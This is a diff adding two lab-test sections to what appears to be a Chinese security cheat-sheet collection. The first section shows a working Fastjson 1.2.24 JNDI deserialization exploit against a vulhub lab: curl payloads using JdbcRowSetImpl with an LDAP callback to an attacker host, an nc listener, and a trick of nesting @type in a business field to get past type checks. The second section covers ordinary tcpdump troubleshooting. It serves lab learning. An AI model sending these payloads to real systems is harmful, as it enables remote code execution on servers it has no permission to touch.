@@ -8222,6 +8222,41 @@ JNDI 那条：
 
 前提是目标能出网、JDK 没关 `com.sun.jndi.ldap.object.trustURLCodebase`（8u191 之后默认关），关了就改本地 gadget 链。
 
+### 实测（vulhub fastjson 1.2.24 · JDK 8u102）
+
+先把靶场里那个应用的真实入参搞对——它的接口是 `{"name":"hello","age":20}` 这种 POJO。所以根级别的 `@type` 会被框架先拦下：
+
+```bash
+$ curl -s -o /dev/null -w "HTTP %{http_code}\n" -X POST http://127.0.0.1:8090/ \
+  -H "Content-Type: application/json" \
+  --data '{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://192.168.31.248:1389/Exploit","autoCommit":true}'
+HTTP 500
+# 容器日志：com.alibaba.fastjson.JSONException: type not match
+```
+
+**把 `@type` 塞进业务字段里，就通了**（同时在宿主机 1389 起一个裸监听）：
+
+```bash
+$ nc -l 1389 > hit.bin &
+$ curl -s -o /dev/null -w "HTTP %{http_code}\n" -X POST http://127.0.0.1:8090/ \
+  -H "Content-Type: application/json" \
+  --data '{"name":{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://192.168.31.248:1389/Exploit","autoCommit":true},"age":20}'
+HTTP 500
+
+$ wc -c < hit.bin
+14
+$ xxd hit.bin
+0000000: 300c 0201 0160 0702 0103 0400 8000      0....`........
+```
+
+那 14 个字节是 **LDAP BindRequest 的 BER 编码**（`30 0c` 是 SEQUENCE，`60 07` 是 BindRequest），说明目标真的按我们给的地址发起了 JNDI 查询。
+
+**三条实测结论**：
+
+1. **HTTP 500 不等于没打中。** 我方没有真正的 LDAP 服务，目标查不到就抛异常返 500——这正是"触发了"的证据。判断要看**监听端有没有收到连接**，不是看返回码。
+2. **`@type` 的位置比内容重要。** 同一个 payload，放在根节点被 `type not match` 挡掉，塞进业务字段里就执行了。这就是"打不通怎么查"第 1 条说的"入口在别的字段"。
+3. **验证阶段用一个裸 `nc` 监听就够**，不需要搭完整 LDAP 服务器——能收到 bind 请求就证明反序列化发生了。
+
 ## 打不通怎么查
 
 1. **DNS 都没回**：说明 `@type` 没被解析，可能根本不是 Fastjson，或者入口在别的字段（比如被包了一层 `{"data":...}`）。
@@ -12793,6 +12828,54 @@ icmp                         只看 ICMP
 - 要逐包点开看、要重组成流：Wireshark
 - 只要 URL / Host 列表：`tshark -Y http.request -T fields -e http.host -e http.request.uri`
 - 只要流量统计：`tshark -z conv,tcp`、iftop、ntopng
+
+## 实测（CentOS 7 / tcpdump 4.9.2）
+
+**坑一：抓本机到本机的流量，抓 eth0 是空的**
+
+服务在 `127.0.0.1:8983`，我从这台机器上请求它，然后在 `ens33` 上抓：
+
+```bash
+$ tcpdump -i ens33 -nn -c 3 "port 8983"
+listening on ens33, link-type EN10MB (Ethernet), capture size 262144 bytes
+0 packets captured
+0 packets received by filter
+```
+
+**包抓到了 0 个。** 因为本机访问本机走的是回环口，根本不经过物理网卡。
+
+换成 `-i any`：
+
+```bash
+$ tcpdump -i any -nn -c 4 "port 8983"
+22:58:23.278587 IP 127.0.0.1.55564 > 127.0.0.1.8983: Flags [S], seq 582056972, win 43690, options [mss 65495,sackOK,TS ...], length 0
+22:58:23.278605 IP 127.0.0.1.8983 > 127.0.0.1.55564: Flags [S.], seq 1694015237, ack 582056973, win 43690, ...
+22:58:23.278614 IP 127.0.0.1.55564 > 127.0.0.1.8983: Flags [.], ack 1, win 342, ...
+22:58:23.278649 IP 127.0.0.1.55564 > 127.0.0.1.8983: Flags [P.], seq 1:84, ack 1, ...
+```
+
+三次握手（`S` → `S.` → `.`）和第一个数据包（`P.`）都在。**排查本机服务时，`-i any` 比 `-i eth0` 可靠**。
+
+**坑二：`-w` 存下来的文件，抓不到包也是合法文件**
+
+```bash
+$ ls -l /tmp/a.pcap
+-rw-r--r-- 1 root root 24 ...      # 24 字节 = 只有一个 pcap 文件头
+$ tcpdump -nn -r /tmp/a.pcap
+（无输出）
+```
+
+所以"`-r` 读出来是空"不一定是文件坏了，先看你当时抓的是不是对的网卡。
+
+**能抓到的例子（DNS）**：
+
+```bash
+$ tcpdump -i ens33 -nn -c 3 "port 53"
+22:57:16.701933 IP 192.168.31.248.47638 > 192.168.31.1.53: 51673+ [1au] A? example.com. (40)
+22:57:16.711494 IP 192.168.31.1.53 > 192.168.31.248.47638: 51673 2/0/0 A 172.66.147.243, A 104.20.23.154 (61)
+```
+
+请求和应答配对出现，`A?` 是查询、`2/0/0` 是应答的资源记录数——排查 DNS 解析问题时，先确认"请求到底发出去没有"，比在应用日志里猜快。
 
 延伸阅读：[sqlmap 参数速查](https://www.souljian.cn/p/sqlmap-options-cheatsheet/) · [nmap](https://www.souljian.cn/p/nmap-scan-commands-cheatsheet/) · [nc 用法与参数速查](https://www.souljian.cn/p/netcat-nc-commands-cheatsheet/) · [lsof 用法与参数速查](https://www.souljian.cn/p/lsof-command-usage/)
 
